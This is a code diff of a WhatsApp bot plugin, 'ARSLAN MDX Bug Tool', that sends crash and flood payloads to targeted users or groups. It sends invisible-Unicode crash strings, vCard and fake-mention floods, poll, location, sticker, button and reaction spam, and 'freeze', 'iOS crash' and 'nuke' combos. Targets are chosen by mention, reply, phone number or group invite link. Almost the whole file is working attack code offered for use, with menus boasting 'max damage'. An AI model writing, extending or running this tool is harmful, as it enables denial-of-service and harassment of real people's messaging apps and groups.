@@ -1,28 +1,39 @@
+/**
+ * ═══════════════════════════════════════════════════════════
+ *  🐛 BUG.JS — ARSLAN MDX Bug Tool v6.0
+ *  ESM | ctx-based | Premium UI | Auto-target | 12 methods
+ * ═══════════════════════════════════════════════════════════
+ */
+
 import { delay } from "@whiskeysockets/baileys";
 import logger from "../utils/logger.js";
 
-// ── COOLDOWN MAP ──────────────────────────────────────────────────────────────
+// ════════════════════════════════════════════════════════════
+//  COOLDOWN
+// ════════════════════════════════════════════════════════════
 const cooldowns = new Map();
 const COOLDOWN_MS = 3000;
 
-function checkCooldown(userId) {
+function checkCooldown(id) {
   const now = Date.now();
-  if (cooldowns.has(userId)) {
-    const diff = now - cooldowns.get(userId);
+  if (cooldowns.has(id)) {
+    const diff = now - cooldowns.get(id);
     if (diff < COOLDOWN_MS) return Math.ceil((COOLDOWN_MS - diff) / 1000);
   }
-  cooldowns.set(userId, now);
+  cooldowns.set(id, now);
   return 0;
 }
 
-// ── PAYLOADS ──────────────────────────────────────────────────────────────────
+// ════════════════════════════════════════════════════════════
+//  PAYLOAD GENERATORS
+// ════════════════════════════════════════════════════════════
 
-// 1. Unicode crash — 9999 invisible chars
+// 1. Unicode crash — 9999 invisible chars from pool of 24
 const POOL = [
-  "\u200B","\u200C","\u200D","\u2060","\uFEFF","\u00AD",
-  "\u180E","\u034F","\u115F","\u1160","\u17B4","\u17B5",
-  "\u3164","\u0000","\u200E","\u200F","\u202A","\u202C",
-  "\u2028","\u2029","\u206A","\u206B","\u206C","\u206D",
+  "​","‌","‍","⁠","﻿","­",
+  "᠎","͏","ᅟ","ᅠ","឴","឵",
+  "ㅤ","\u0000","‎","‏","‪","‬",
+  " "," ","⁪","⁫","⁬","⁭",
 ];
 const crashStr = (n = 9999) =>
   Array.from({ length: n }, (_, i) => POOL[i % POOL.length]).join("");
@@ -35,23 +46,22 @@ const vcardBulk = (n = 250) =>
       `FN:ARSLAN_${String(i).padStart(4, "0")}`,
       "ORG:ArslaTechs Bug;",
       `TEL;type=CELL;waid=923${String(i).padStart(9,"0")}:+923${String(i).padStart(9,"0")}`,
-      `EMAIL:bug${i}@arslanmd.com`,
       "END:VCARD",
     ].join("\n"),
-    displayName: `ARSLAN_${String(i).padStart(4,"0")}`,
+    displayName: `ARSLAN_${String(i).padStart(4, "0")}`,
   }));
 
 // 3. Fake mention jids — 512
 const fakeJids = (n = 512) =>
   Array.from({ length: n }, (_, i) =>
-    `923${String(i).padStart(9,"0")}@s.whatsapp.net`
+    `923${String(i).padStart(9, "0")}@s.whatsapp.net`
   );
 
 // 4. Poll — 20 options
 const pollPayload = () => ({
   poll: {
     name: "⚡ ARSLAN MDX — ArslaTechs",
-    values: Array.from({ length: 20 }, (_, i) => `BUG_${String(i).padStart(2,"0")}`),
+    values: Array.from({ length: 20 }, (_, i) => `BUG_${String(i).padStart(2, "0")}`),
     selectableCount: 20,
   },
 });
@@ -61,26 +71,26 @@ const locPayload = () => ({
   location: {
     degreesLatitude:  31.5204 + Math.random() * 0.05,
     degreesLongitude: 74.3587 + Math.random() * 0.05,
-    name: "ARSLAN MDX Bug — ArslaTechs",
+    name: "⚡ ARSLAN MDX",
     address: "Lahore, Pakistan",
   },
 });
 
-// 6. Blank sticker
+// 6. Blank sticker (1×1 WebP)
 const blankWebp = Buffer.from(
   "UklGRlYAAABXRUJQVlA4IEoAAADQAQCdASoBAAEAAUAmJZQCdAEO/gHOAAD++P///////////////////////wA=",
   "base64"
 );
 
-// 7. Button crash — unsupported buttons
+// 7. Button crash — 20 unsupported buttons
 const buttonCrash = () => ({
   viewOnceMessage: {
     message: {
       buttonsMessage: {
         contentText: "⚡ ARSLAN MDX",
-        footerText:  "ArslaTechs",
+        footerText: "ArslaTechs",
         buttons: Array.from({ length: 20 }, (_, i) => ({
-          buttonId:   `btn_${i}`,
+          buttonId: `btn_${i}`,
           buttonText: { displayText: `BUG_${i}` },
           type: 1,
         })),
@@ -90,35 +100,28 @@ const buttonCrash = () => ({
   },
 });
 
-// 8. Reaction flood — invalid emoji reactions
+// 8. Reaction emojis
 const REACTIONS = ["💀","☠️","🤯","💥","⚡","🔥","❌","⛔","🚫","💣"];
-const reactionFlood = async (sock, jid, msgKey, n = 20) => {
+
+// ════════════════════════════════════════════════════════════
+//  SEND HELPERS
+// ════════════════════════════════════════════════════════════
+const sendCrash = async (sock, jid, n) => {
   for (let i = 0; i < n; i++) {
-    await sock.sendMessage(jid, {
-      react: {
-        text: REACTIONS[i % REACTIONS.length],
-        key:  msgKey,
-      },
-    });
-    await delay(100);
+    await sock.sendMessage(jid, { text: crashStr() });
+    await delay(200);
   }
 };
 
-// ── SEND HELPERS ──────────────────────────────────────────────────────────────
-const sendCrash   = async (sock, jid, n) => {
-  for (let i = 0; i < n; i++) {
-    await sock.sendMessage(jid, { text: crashStr() });
-    await delay(250);
-  }
-};
-const sendVcard   = async (sock, jid, n) => {
+const sendVcard = async (sock, jid, n) => {
   for (let i = 0; i < n; i++) {
     await sock.sendMessage(jid, {
       contacts: { displayName: "⚡ ARSLAN MDX", contacts: vcardBulk(250) },
     });
-    await delay(400);
+    await delay(350);
   }
 };
+
 const sendMention = async (sock, jid, n) => {
   for (let i = 0; i < n; i++) {
     const jids = fakeJids(512);
@@ -126,21 +129,24 @@ const sendMention = async (sock, jid, n) => {
       text: jids.map(j => "@" + j.split("@")[0]).join(" "),
       mentions: jids,
     });
-    await delay(400);
+    await delay(350);
   }
 };
-const sendPoll    = async (sock, jid, n) => {
+
+const sendPoll = async (sock, jid, n) => {
   for (let i = 0; i < n; i++) {
     await sock.sendMessage(jid, pollPayload());
-    await delay(300);
+    await delay(250);
   }
 };
-const sendLoc     = async (sock, jid, n) => {
+
+const sendLoc = async (sock, jid, n) => {
   for (let i = 0; i < n; i++) {
     await sock.sendMessage(jid, locPayload());
-    await delay(200);
+    await delay(150);
   }
 };
+
 const sendSticker = async (sock, jid, n) => {
   for (let i = 0; i < n; i++) {
     await sock.sendMessage(jid, {
@@ -148,207 +154,275 @@ const sendSticker = async (sock, jid, n) => {
       mimetype: "image/webp",
       isAnimated: false,
     });
-    await delay(300);
+    await delay(250);
   }
 };
-const sendButton  = async (sock, jid, n) => {
+
+const sendButton = async (sock, jid, n) => {
   for (let i = 0; i < n; i++) {
     await sock.sendMessage(jid, { ...buttonCrash() });
-    await delay(300);
+    await delay(250);
   }
 };
 
-// ── UI BUILDER ────────────────────────────────────────────────────────────────
-const bugUI = (method, target, rounds, extra = "") =>
-  `> ⚡ *ARSLAN MDX — BUG TOOL*
-> ────────────────────────
-> 📌 *Method:* ${method}
-> 🎯 *Target:* ${target}
-> 🔁 *Rounds:* ${rounds}${extra ? `\n> ${extra}` : ""}
-> ────────────────────────
-> 💫 _POWERED BY ARSLAN MD_ 💫`;
+const sendReact = async (sock, jid, msgKey, n) => {
+  for (let i = 0; i < n; i++) {
+    await sock.sendMessage(jid, {
+      react: { text: REACTIONS[i % REACTIONS.length], key: msgKey },
+    });
+    await delay(80);
+  }
+};
 
-const doneUI = (method, target) =>
-  `> ✅ *Attack Complete!*
-> ────────────────────────
-> 📌 *Method:* ${method}
-> 🎯 *Target:* ${target}
-> ────────────────────────
-> 💫 _POWERED BY ARSLAN MD_ 💫`;
+// ════════════════════════════════════════════════════════════
+//  PREMIUM UI
+// ════════════════════════════════════════════════════════════
+const D = "─────────────────────";
+const F = `\n> 💫 _Powered By *ARSLAN MD* | ArslaTechs_ 💫`;
 
-const errorUI = (msg) =>
-  `> ❌ *Error*
-> ────────────────────────
-> ${msg}
-> 💫 _POWERED BY ARSLAN MD_ 💫`;
+const helpMenu = (prefix) =>
+`╔══════════════════════╗
+║  ⚡ *ARSLAN MDX BUG TOOL* ⚡  ║
+╚══════════════════════╝
 
-const helpUI = (prefix) =>
-  `> ⚡ *ARSLAN MDX — BUG MENU*
-> ════════════════════════
-> 🔸 \`${prefix}bug crash\` — Unicode crash flood
-> 🔸 \`${prefix}bug vcard\` — 250 contacts flood
-> 🔸 \`${prefix}bug mention\` — 512 fake mentions
-> 🔸 \`${prefix}bug poll\` — 20-option poll flood
-> 🔸 \`${prefix}bug loc\` — Location spam
-> 🔸 \`${prefix}bug sticker\` — Sticker spam
-> 🔸 \`${prefix}bug button\` — Button crash
-> 🔸 \`${prefix}bug react\` — Reaction flood
-> 🔸 \`${prefix}bug freeze\` — Android freeze
-> 🔸 \`${prefix}bug ios\` — iOS crash
-> 🔸 \`${prefix}bug nuke\` — 💥 FULL NUKE (all)
-> 🔸 \`${prefix}bug group\` — Group crash
-> ════════════════════════
-> 📌 *Usage:*
-> \`${prefix}bug <method> @mention [n]\`
-> \`${prefix}bug <method> 923xxxxxxxx [n]\`
-> \`${prefix}bug group https://chat.whatsapp.com/xxx [n]\`
-> ────────────────────────
-> 💫 _POWERED BY ARSLAN MD_ 💫`;
+> 🔴 *CRASH ATTACKS*
+> ${D}
+> 🧨 \`${prefix}bug crash\` — Unicode 9999 char crash
+> 📇 \`${prefix}bug vcard\` — 250 VCard contact flood
+> 👥 \`${prefix}bug mention\` — 512 fake mentions
+> 🗳️ \`${prefix}bug poll\` — 20-option poll flood
+> 📍 \`${prefix}bug loc\` — Location spam
+> 🖼️ \`${prefix}bug sticker\` — Blank sticker spam
+> 🔘 \`${prefix}bug button\` — Button crash
+> 💢 \`${prefix}bug react\` — Rapid reaction flood
 
-// ── RESOLVE TARGET ────────────────────────────────────────────────────────────
+> 🟡 *COMBO ATTACKS*
+> ${D}
+> 🥶 \`${prefix}bug freeze\` — Android freeze combo
+> 🍎 \`${prefix}bug ios\` — iPhone crash combo
+> 👥 \`${prefix}bug group\` — Group crash attack
+
+> 🔴 *NUKE*
+> ${D}
+> 💥 \`${prefix}bug nuke\` — ALL attacks combined!
+
+> ⚙️ *USAGE*
+> ${D}
+> • \`${prefix}bug crash\` → targets sender
+> • \`${prefix}bug crash @tag\` → mentions someone
+> • \`${prefix}bug crash 923xxxxxxxx\` → by number
+> • Reply karo kisi pe + \`${prefix}bug crash\`
+> • \`${prefix}bug crash @tag 10\` → custom rounds
+${F}`;
+
+const attackUI = (method, icon, target, rounds, note) =>
+`> ${icon} *${method}*
+> ${D}
+> 🎯 *Target:* \`${target}\`
+> 🔁 *Rounds:* ${rounds}
+> ⚡ *Status:* Launching...
+> 📌 ${note}
+${F}`;
+
+const doneUI = (method, icon, target, rounds) =>
+`> ${icon} *${method} — DONE!*
+> ${D}
+> 🎯 *Target:* \`${target}\`
+> ✅ *Rounds:* ${rounds} completed
+> 💣 Attack delivered!
+${F}`;
+
+const errUI = (msg) =>
+`> ❌ *Error*
+> ${D}
+> \`${msg}\`
+${F}`;
+
+// ════════════════════════════════════════════════════════════
+//  COMMAND META
+// ════════════════════════════════════════════════════════════
+const CMD = {
+  crash:   { icon: "🧨", label: "Unicode Crash",   note: "9999 invisible chars/round"    },
+  vcard:   { icon: "📇", label: "VCard Flood",      note: "250 contacts/round"            },
+  mention: { icon: "👥", label: "Mention Flood",    note: "512 fake jids/round"           },
+  poll:    { icon: "🗳️", label: "Poll Flood",       note: "20 options/poll"               },
+  loc:     { icon: "📍", label: "Location Spam",    note: "Random Lahore coords"          },
+  sticker: { icon: "🖼️", label: "Sticker Spam",     note: "Blank WebP sticker"           },
+  button:  { icon: "🔘", label: "Button Crash",     note: "20 unsupported buttons"        },
+  react:   { icon: "💢", label: "Reaction Flood",   note: "10 emoji rapid fire"           },
+  freeze:  { icon: "🥶", label: "Android Freeze",   note: "Crash + Loc + Sticker combo"  },
+  ios:     { icon: "🍎", label: "iOS Crash",        note: "Mention + Crash + VCard combo" },
+  nuke:    { icon: "💥", label: "FULL NUKE",        note: "ALL methods — max damage"      },
+  group:   { icon: "👥", label: "Group Crash",      note: "Multi-method group attack"     },
+};
+
+const DEFAULTS = {
+  crash: 10, vcard: 3, mention: 5, poll: 5,
+  loc: 10, sticker: 10, button: 5, react: 20,
+  freeze: 15, ios: 8, nuke: 3, group: 3,
+};
+
+// ════════════════════════════════════════════════════════════
+//  RESOLVE TARGET — always has sender fallback
+// ════════════════════════════════════════════════════════════
 function resolveTarget(ctx) {
-  // 1. @mention
-  const mentioned = ctx.msg?.message?.extendedTextMessage?.contextInfo?.mentionedJid;
+  const m = ctx.msg?.message || {};
+
+  // 1. @mention in any message type
+  const ctxInfo =
+    m.extendedTextMessage?.contextInfo ||
+    m.imageMessage?.contextInfo ||
+    m.videoMessage?.contextInfo ||
+    m.audioMessage?.contextInfo ||
+    m.documentMessage?.contextInfo;
+
+  const mentioned = ctxInfo?.mentionedJid;
   if (mentioned?.length) return mentioned[0];
 
-  // 2. quoted sender
-  const quoted = ctx.msg?.message?.extendedTextMessage?.contextInfo?.participant;
-  if (quoted) return quoted;
+  // 2. quoted message participant
+  const quoted = ctxInfo?.participant || ctxInfo?.remoteJid;
+  if (quoted && !quoted.endsWith("@g.us")) return quoted;
 
-  // 3. raw number in args
-  const raw = ctx.args?.[1];
-  if (raw && /^\d{7,15}$/.test(raw)) return raw + "@s.whatsapp.net";
+  // 3. raw phone number in args (7-15 digits)
+  const numArg = (ctx.args || []).find(a => /^\d{7,15}$/.test(a));
+  if (numArg) return numArg + "@s.whatsapp.net";
 
-  return null;
+  // 4. fallback — sender khud target
+  return ctx.sender;
 }
 
-// ── PLUGIN EXPORT ─────────────────────────────────────────────────────────────
+// ════════════════════════════════════════════════════════════
+//  PLUGIN EXPORT — matches repo loadPlugins() format
+// ════════════════════════════════════════════════════════════
 export const pluginName = {
   name: "bug",
   aliases: ["bugger", "wa-bug", "wabug"],
 
   async run(ctx) {
     const { sock, msg, prefix, sender } = ctx;
-    const jid    = msg.key.remoteJid;
-    const sub    = (ctx.args?.[0] || "help").toLowerCase();
+    const from = msg.key.remoteJid;
 
-    // cooldown check
+    // args already = parts.slice(1) from message.js handler
+    const sub = (ctx.args?.[0] || "").toLowerCase().trim();
+
+    // cooldown
     const wait = checkCooldown(sender);
     if (wait) {
       return ctx.reply(
-        `> ⏳ *Cooldown Active*\n> ${wait}s baad try karo.\n> 💫 _POWERED BY ARSLAN MD_ 💫`
+        `> ⏳ *Cooldown Active!*\n> ${D}\n> ${wait} second baad try karo.\n${F}`
       );
     }
 
-    // help
-    if (sub === "help" || !sub) {
-      return ctx.reply(helpUI(prefix));
+    // help / menu
+    if (!sub || sub === "menu" || sub === "help") {
+      return ctx.reply(helpMenu(prefix));
     }
 
-    // ── group crash — special case ──────────────────────────────────────────
+    // ── GROUP CRASH — special (needs invite link) ──────────────────
     if (sub === "group") {
-      const link = ctx.args?.[1];
-      const n    = Math.min(parseInt(ctx.args?.[2]) || 3, 10);
-      if (!link || !link.includes("chat.whatsapp.com/")) {
-        return ctx.reply(errorUI(`Group link do:\n> \`${prefix}bug group https://chat.whatsapp.com/xxx [n]\``));
+      const link = (ctx.args || []).find(a => a.includes("chat.whatsapp.com/"));
+      const nArg = (ctx.args || []).find(a => /^\d{1,2}$/.test(a));
+      const n    = Math.min(parseInt(nArg) || DEFAULTS.group, 10);
+
+      if (!link) {
+        return ctx.reply(
+          `> 👥 *Group Crash*\n> ${D}\n> Group invite link do:\n> \`${prefix}bug group https://chat.whatsapp.com/xxx [n]\`\n${F}`
+        );
       }
       try {
         await ctx.react("⏳");
         const code = link.split("chat.whatsapp.com/")[1].trim();
         const info = await sock.groupGetInviteInfo(code);
         const gJid = info.id;
-        logger.bug(`group crash → ${gJid} x${n}`);
-        await ctx.reply(bugUI("Group Crash", info.subject, n));
+        logger.bug(`group → ${gJid} x${n}`);
+        await ctx.reply(attackUI("Group Crash", "👥", info.subject, n, "Multi-method group attack"));
         for (let i = 0; i < n; i++) {
           await sendCrash(sock, gJid, 3);
           await sendVcard(sock, gJid, 1);
           await sendMention(sock, gJid, 2);
           await sendPoll(sock, gJid, 2);
-          await delay(500);
+          await delay(400);
         }
         await ctx.react("✅");
-        await ctx.reply(doneUI("Group Crash", info.subject));
-      } catch (err) {
-        logger.err("group crash:", err.message);
+        return ctx.reply(doneUI("Group Crash", "👥", info.subject, n));
+      } catch (e) {
+        logger.err("group:", e.message);
         await ctx.react("❌");
-        await ctx.reply(errorUI(err.message));
+        return ctx.reply(errUI(e.message));
       }
-      return;
     }
 
-    // ── all other commands need a target ────────────────────────────────────
+    // unknown sub-command → show help
+    if (!CMD[sub]) {
+      return ctx.reply(helpMenu(prefix));
+    }
+
+    // resolve target (always returns something — sender fallback)
     const target = resolveTarget(ctx);
-    if (!target) {
-      return ctx.reply(
-        `> ❌ *Target nahi mila!*\n> ────────────────────────\n> @mention karo, reply karo, ya number do:\n> \`${prefix}bug ${sub} 923xxxxxxxx [n]\`\n> 💫 _POWERED BY ARSLAN MD_ 💫`
-      );
-    }
+    const display = target.replace("@s.whatsapp.net", "").replace("@g.us", "");
 
-    const n = Math.min(parseInt(ctx.args?.[2]) || getDefault(sub), 50);
+    // round count — 1-2 digit number in args that isn't a phone number
+    const roundArg = (ctx.args || []).find(a => /^\d{1,2}$/.test(a) && parseInt(a) <= 50);
+    const n = Math.min(parseInt(roundArg) || DEFAULTS[sub], 50);
+
+    const { icon, label, note } = CMD[sub];
 
     try {
       await ctx.react("⏳");
       logger.bug(`${sub} → ${target} x${n}`);
+      await ctx.reply(attackUI(label, icon, display, n, note));
 
       switch (sub) {
-
         case "crash":
-          await ctx.reply(bugUI("Unicode Crash Text", target, n, "9999 invisible chars per round"));
           await sendCrash(sock, target, n);
           break;
 
         case "vcard":
-          await ctx.reply(bugUI("VCard Flood", target, n, "250 contacts per round"));
           await sendVcard(sock, target, n);
           break;
 
         case "mention":
-          await ctx.reply(bugUI("Mention Flood", target, n, "512 fake jids per round"));
           await sendMention(sock, target, n);
           break;
 
         case "poll":
-          await ctx.reply(bugUI("Poll Flood", target, n, "20 options per poll"));
           await sendPoll(sock, target, n);
           break;
 
         case "loc":
-          await ctx.reply(bugUI("Location Spam", target, n, "Random Lahore coords"));
           await sendLoc(sock, target, n);
           break;
 
         case "sticker":
-          await ctx.reply(bugUI("Sticker Spam", target, n, "Blank WebP sticker"));
           await sendSticker(sock, target, n);
           break;
 
         case "button":
-          await ctx.reply(bugUI("Button Crash", target, n, "20 unsupported buttons"));
           await sendButton(sock, target, n);
           break;
 
         case "react":
-          await ctx.reply(bugUI("Reaction Flood", target, n, "10 emoji reactions rapid fire"));
-          await reactionFlood(sock, jid, msg.key, n);
+          await sendReact(sock, from, msg.key, n);
           break;
 
         case "freeze":
-          await ctx.reply(bugUI("Android Freeze", target, n, "Crash + Location combo"));
+          // Android freeze — crash + location + sticker combo
           await sendCrash(sock, target, n);
           await sendLoc(sock, target, 5);
+          await sendSticker(sock, target, 3);
           break;
 
         case "ios":
-          await ctx.reply(bugUI("iOS Crash", target, n, "Mention + Crash combo"));
-          await sendMention(sock, target, n);
-          await sendCrash(sock, target, 5);
+          // iOS crash — mention + crash + vcard combo
+          await sendMention(sock, target, Math.ceil(n / 2));
+          await sendCrash(sock, target, Math.ceil(n / 2));
+          await sendVcard(sock, target, 2);
           break;
 
         case "nuke": {
-          const rounds = Math.min(parseInt(ctx.args?.[2]) || 3, 10);
-          await ctx.reply(bugUI("💥 FULL NUKE", target, rounds, "ALL methods active"));
-          for (let i = 0; i < rounds; i++) {
-            logger.bug(`nuke round ${i + 1}/${rounds}`);
+          const r = Math.min(n, 10);
+          for (let i = 0; i < r; i++) {
+            logger.bug(`💥 nuke round ${i + 1}/${r}`);
             await sendCrash(sock, target, 5);
             await sendVcard(sock, target, 1);
             await sendMention(sock, target, 2);
@@ -356,42 +430,21 @@ export const pluginName = {
             await sendLoc(sock, target, 3);
             await sendSticker(sock, target, 2);
             await sendButton(sock, target, 2);
-            await reactionFlood(sock, jid, msg.key, 10);
-            await delay(600);
+            await sendReact(sock, from, msg.key, 10);
+            await delay(500);
           }
           break;
         }
-
-        default:
-          return ctx.reply(helpUI(prefix));
       }
 
       await ctx.react("✅");
-      await ctx.reply(doneUI(sub.toUpperCase(), target));
+      await ctx.reply(doneUI(label, icon, display, n));
       logger.ok(`${sub} done → ${target}`);
 
-    } catch (err) {
-      logger.err(`bug ${sub}:`, err.message);
+    } catch (e) {
+      logger.err(`bug ${sub}:`, e.message);
       await ctx.react("❌");
-      await ctx.reply(errorUI(err.message));
+      await ctx.reply(errUI(e.message));
     }
   },
 };
-
-// ── DEFAULT REPEAT VALUES ─────────────────────────────────────────────────────
-function getDefault(sub) {
-  const map = {
-    crash:   10,
-    vcard:   3,
-    mention: 5,
-    poll:    5,
-    loc:     10,
-    sticker: 10,
-    button:  5,
-    react:   20,
-    freeze:  15,
-    ios:     8,
-    nuke:    3,
-  };
-  return map[sub] || 5;
-}
